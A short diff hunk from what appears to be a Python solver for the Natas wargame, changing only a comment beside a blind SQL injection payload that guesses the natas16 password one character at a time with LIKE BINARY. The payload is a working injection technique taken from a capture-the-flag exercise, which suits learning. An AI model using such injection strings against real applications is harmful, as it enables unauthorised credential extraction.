@@ -186,8 +186,8 @@ while True:
 
         test = found + char
 
-        payload = (                                       # The input used to check the combinations 
-            f'natas16" AND password LIKE BINARY "{test}%' # of the password
+        payload = (                                       # The input used to check the  
+            f'natas16" AND password LIKE BINARY "{test}%' # combinations of the password
         )
 
         response = session.get(            # Sends a get request
